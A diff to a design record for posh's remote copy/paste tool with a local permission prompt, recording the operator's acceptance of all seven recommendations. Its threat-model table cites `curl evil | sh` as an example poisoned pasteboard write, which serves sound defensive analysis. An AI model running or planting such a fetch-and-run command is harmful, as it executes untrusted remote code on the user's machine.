@@ -3,7 +3,8 @@ status: proposed
 date: 2026-12-24
 promotion-criteria: "DESIGN ONLY (posh#269). Nothing here is built. To
   `experimental`: the commit that lands the first working version, groomed
-  from this record after the operator has ruled on 'Open questions'."
+  from this record. The operator ruled on its seven questions on
+  2026-12-26 (all recommendations accepted)."
 ---
 
 # Remote pasteboard tool (`posh copy`, `posh paste`) with a permission prompt
@@ -70,7 +71,7 @@ five ways:
 - Both are the pasteboard case of one generic verb pair, `posh sink write
   <endpoint>` and `posh sink read <endpoint>`, where the endpoint is
   `pasteboard`. Part 2 of posh#269 adds more endpoints to the same verbs.
-  (The names are open question Q5.)
+  (The names were ruled under Q5.)
 
 Exit status and the one line on stderr:
 
@@ -178,7 +179,7 @@ Rules of the prompt:
 | Deny, and stop asking until I detach | every later request of the same kind (read or write) from the same host is refused without a prompt | when this viewport detaches or exits |
 
 - There is **no standing grant for reads**, and no grant that outlives the
-  viewport. (Open question Q3.)
+  viewport. (Ruled under Q3.)
 - A grant is **per host, not per program or per session.** The program and
   session names are the remote host's claims. A compromised host can claim
   anything, so a grant "for this program" would promise something posh
@@ -214,7 +215,7 @@ One of these, as the exit status and one line:
 
 The remote learns nothing about the pasteboard's content or size on a
 refusal. It does learn whether somebody was at the keyboard (denied versus
-nobody answered). (Open question Q7.)
+nobody answered). (Ruled under Q7.)
 
 ### Levers
 
@@ -224,7 +225,7 @@ nobody answered). (Open question Q7.)
 | `POSH_PASTEBOARD=0` | remote host | unset | The remote peer does not create the socket. The commands fail with exit 3. Read at each connect, so it needs no deploy. |
 | `POSH_COPY_CMD`, `POSH_PASTE_CMD` | local machine | auto (Q6) | The program that sets or reads the pasteboard. |
 | `POSH_PASTEBOARD_TIMEOUT` | local machine | `30` | Seconds until "nobody answered". |
-| `POSH_OSC52` | local machine | see Q4 | Whether the old silent OSC 52 write path stays as it is. |
+| `POSH_OSC52` | local machine | under the grants (Q4) | By default an OSC 52 write from a host goes under the same grants and prompt. One setting restores today's silent forwarding; its value names are for the implementing issue. |
 
 ## Examples
 
@@ -375,7 +376,7 @@ In words:
 ### The local pasteboard helper
 
 The viewport sets and reads the pasteboard by running a program, not by
-printing OSC 52 (open question Q6):
+printing OSC 52 (ruled under Q6):
 
 | Platform | Write | Read | "Concealed" check |
 |---|---|---|---|
@@ -407,11 +408,11 @@ is trusted.
 | 1 | **A compromised remote host** asks for the pasteboard, lies about who asks. | Every read is prompted; nothing on the remote side can skip the prompt, because the grant is held and checked locally. The prompt separates what posh knows (the host) from what the host claims. Grants are per host only. **Not solved:** if the operator allows it, the host has the text. |
 | 2 | **An agent floods prompts** to wear the operator down or to block their work. | The banner never takes the keyboard. One request is shown at a time; at most 4 wait per host; more are refused as `busy` at once. After a Deny, the same host cannot raise a new prompt for 10 s. "Deny, and stop asking" silences the host for the life of the viewport. Counters record it. |
 | 3 | **A paste carries a secret:** an allowed read hands over more than the operator thought. | The read prompt states the size and line count, offers *Show what would be sent*, and says plainly that it cannot be undone. No standing read grant exists. **Not solved:** posh cannot know that a text is a secret. |
-| 4 | **A read right after the operator copied a password.** | The same prompt, plus the concealed-mark warning and second confirmation on macOS. With the proposed default (Q1) reads are off until the operator turns them on. **Not solved** on Linux, or for a password copied by hand from a page: there is no mark to read. |
+| 4 | **A read right after the operator copied a password.** | The same prompt, plus the concealed-mark warning and second confirmation on macOS. With the ruled default (Q1) reads are off until the operator turns them on. **Not solved** on Linux, or for a password copied by hand from a page: there is no mark to read. |
 | 5 | **A poisoned write:** the remote puts `curl evil \| sh` plus a newline on the pasteboard, and the operator pastes it later. | The write prompt shows the text with control characters visible and warns about a trailing newline and about escape characters. Under a standing grant each write is announced in the banner and is at most 64 KiB. **Not solved:** an operator who allows without reading. |
 | 6 | **Stolen keystrokes:** the prompt appears while the operator types, and a key meant for the shell answers it. | The banner takes no keys. The prompt opens only on `Ctrl-^`. Deny is selected. |
 | 7 | **A painted fake:** the remote host draws a look-alike prompt inside the session. | A fake cannot grant anything: only the local client's own prompt, opened by `Ctrl-^`, produces an answer. A fake can only fool the operator into *thinking* they answered. The real prompt has the palette's border and greys the session behind it. **Partly solved.** |
-| 8 | **The silent OSC 52 path stays open:** a program that is denied just prints OSC 52 instead. | Today this bypasses everything for writes. Q4 asks to put it under the same grants. Until that is ruled and built, the write prompt is a courtesy, not a boundary. Stated plainly. |
+| 8 | **The silent OSC 52 path stays open:** a program that is denied just prints OSC 52 instead. | Today this bypasses everything for writes. The ruling on Q4 puts it under the same grants, built in the same change as the feature. A build that ships the feature without it has a write prompt that is a courtesy, not a boundary. Stated plainly. |
 | 9 | **Another user on the remote host** uses the socket. | The socket's directory is `0700`. Root on the remote host is threat 1. Any process of the operator's own account there may ask; that is the feature. |
 | 10 | **A process on the local machine** asks the endpoint. | Out of scope: such a process can already read the pasteboard itself. |
 | 11 | **Content leaks into logs or recordings.** | Logs and counters carry sizes and verdicts, never text. A read prompt shows no text unless asked. A write's text is shown, and a viewport recording (FDR 0018) will hold it; the remote host already had it. |
@@ -448,18 +449,24 @@ Reasons for C:
 
 What C costs: the endpoint must pick a viewport (B gets that for free), and
 it inherits the agent socket's two-client-machines election. A keeps working
-as it does today whatever is chosen, subject to Q4.
+for queries as it does today; its writes go under the grants (Q4).
 
 `posh modal` (the experimental app-raised countdown) is prior art for the
 banner-then-`Ctrl-^` flow and for "the first answer wins, no viewer answers
 at once". It goes through the session daemon and is offered to local viewers
 only, so its carriage is not reused; its interaction design is.
 
-## Open questions for the operator
+## Questions the operator ruled on
 
-Each is the operator's to decide. They are posted through setlist on
-posh#269. The record is written as if each recommendation holds, and the
-ruling's commit corrects it where it does not.
+Each was the operator's to decide. They were posted through setlist on
+posh#269 on 2026-12-24.
+
+**Ruled 2026-12-26** (ledger `r-3ca59d`, posh#269), in the operator's words:
+"Selected option 1: Accept the record and all seven recommendations as
+written". So for every question below, the option named in its
+"Recommendation" line is the ruling. The rest of this record was written as
+if each recommendation held, so the ruling changed no other text. The
+options not chosen stay here as the record of what was weighed.
 
 **Q1. What is served by default on the local machine?**
 - Option 1: nothing, until `POSH_PASTEBOARD` is set.
@@ -547,7 +554,7 @@ posh sends no metrics to a collector today. On the surfaces that exist:
 
 `POSH_PASTEBOARD=off` on the local machine: nothing is advertised, every
 request is refused, no socket is created on the remote host at the next
-connect. `POSH_OSC52` restores the old OSC 52 behaviour if Q4 changes it.
+connect. `POSH_OSC52` restores the old silent OSC 52 write path (Q4).
 Neither needs a deploy.
 
 ## More Information
